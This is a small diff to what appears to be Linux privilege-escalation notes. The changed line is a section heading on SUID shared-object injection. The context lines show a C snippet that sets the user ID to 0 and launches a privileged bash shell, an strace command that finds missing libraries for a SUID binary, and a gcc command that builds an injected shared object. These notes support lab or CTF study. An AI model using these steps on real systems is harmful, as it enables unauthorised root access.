@@ -8,7 +8,7 @@ ssh -L 10000:localhost:10000 user@host_or_ip
              setuid(0);
              system("/bin/bash -p");
      
-### Adding lib.so
+###  SUID / SGID Executables - Shared Object Injection
 strace /usr/local/bin/suid-so 2>&1 | grep -iE "open|access|no such file"  
 gcc -shared -fPIC -o /home/user/.config/libcalc.so /home/user/tools/suid/libcalc.c
 
